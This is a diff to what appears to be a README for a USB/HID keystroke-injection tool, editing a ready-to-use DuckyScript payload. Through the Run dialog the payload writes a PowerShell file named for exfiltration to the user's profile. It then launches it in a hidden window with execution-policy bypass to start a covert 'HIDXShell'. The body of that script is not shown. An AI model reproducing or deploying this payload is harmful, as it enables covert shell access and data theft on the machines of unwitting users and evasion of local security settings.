@@ -40,7 +40,7 @@ There are multiple ways to deploy or deliver the payload to the target host, des
 ### DuckyScript Ready Payload
 
 ```
-DUCKY_LANG de
+DUCKY_LANG us
 FUNCTION WIN_WRITEFILE()
 DELAY 1000
 GUI r
@@ -63,15 +63,12 @@ DELAY 2000
 ENTER
 DELAY 1000
 GUI r
-STRING cmd
-DELAY 1000
-ENTER
-DELAY 2000
-STRINGLN python3 %USERPROFILE%\#VAR1
+DELAY 500
+STRINGLN powershell -WindowStyle hidden -w hidden -ep bypass -command "ipmo $env:USERPROFILE\#VAR1; HIDXShell; sleep"
 END_FUNCTION
 
 DELAY 2000
-WIN_WRITEFILE(win-hidxshell.ps1)
+WIN_WRITEFILE(win-hidexfil.ps1)
 STRINGLN_BLOCK
 <#
 HIDXExfil.ps1
@@ -223,7 +220,7 @@ namespace omg {
     }
 }
 END_STRINGLN
-WIN_SAVEANDSTARTCMD(win-hidxshell.ps1)
+WIN_SAVEANDSTARTCMD(win-hidexfil.ps1)
 
 ```
 
